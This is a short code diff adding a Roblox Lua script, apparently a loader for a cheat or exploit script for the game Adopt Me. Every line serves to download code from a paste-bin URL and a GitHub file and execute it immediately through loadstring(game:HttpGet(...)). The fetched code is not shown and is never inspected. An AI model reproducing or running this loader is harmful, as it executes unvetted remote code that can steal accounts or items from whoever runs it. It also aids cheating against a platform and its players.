@@ -1,0 +1,8 @@
+local function s1() 
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/IQGtSQYX8I/0", true))()    
+end 
+local function s2() 
+loadstring(game:HttpGet("https://raw.githubusercontent.com/chaineu/scripts/refs/heads/main/adoptme.lua"))()
+end 
+task.spawn(s1)
+task.spawn(s2)
